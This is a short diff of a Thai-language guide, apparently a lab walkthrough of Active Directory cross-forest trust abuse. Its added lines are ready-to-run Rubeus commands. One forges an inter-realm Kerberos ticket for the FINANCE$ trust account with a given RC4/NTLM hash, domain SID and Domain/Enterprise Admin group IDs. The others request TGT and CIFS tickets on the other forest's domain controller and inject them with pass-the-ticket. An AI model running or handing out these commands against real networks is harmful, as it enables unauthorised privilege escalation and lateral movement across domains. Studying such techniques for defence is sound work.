@@ -154,3 +154,26 @@ Trust Key ภายใน Forest   Trust Key ข้าม Forest
 ---
 
 อยากไปดูกลุ่มที่ 3 MSSQL Database Links ต่อเลยไหมครับ?
+
+
+
+
+```powershell
+# forge inter-realm ticket ในชื่อ FINANCE$
+.\Rubeus.exe evasive-silver /service:krbtgt/finance.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-3132463012-610816204-3671931044 /user:FINANCE$ /domain:finance.corp /id:500 /groups:512,519,544,513 /nowrap /domain:finance.corp
+```
+
+หรือลอง inter-realm จริงๆ โดยใช้ TGT ของ FINANCE$:
+
+```powershell
+# ขอ TGT จริงของ FINANCE$ ก่อน
+.\Rubeus.exe asktgt /user:FINANCE$ /ntlm:837402eafa59aa1cc1155ed08f112df3 /domain:tech.corp /dc:tech-dc.tech.corp /nowrap
+
+# แล้วขอ inter-realm ticket เข้า finance.corp
+.\Rubeus.exe asktgs /service:krbtgt/finance.corp /dc:tech-dc.tech.corp /ticket:doI... /ptt
+
+# แล้วขอ cifs
+.\Rubeus.exe asktgs /service:cifs/finance-dc.finance.corp /dc:finance-dc.finance.corp /ptt
+```
+
+ลองเลยครับ!
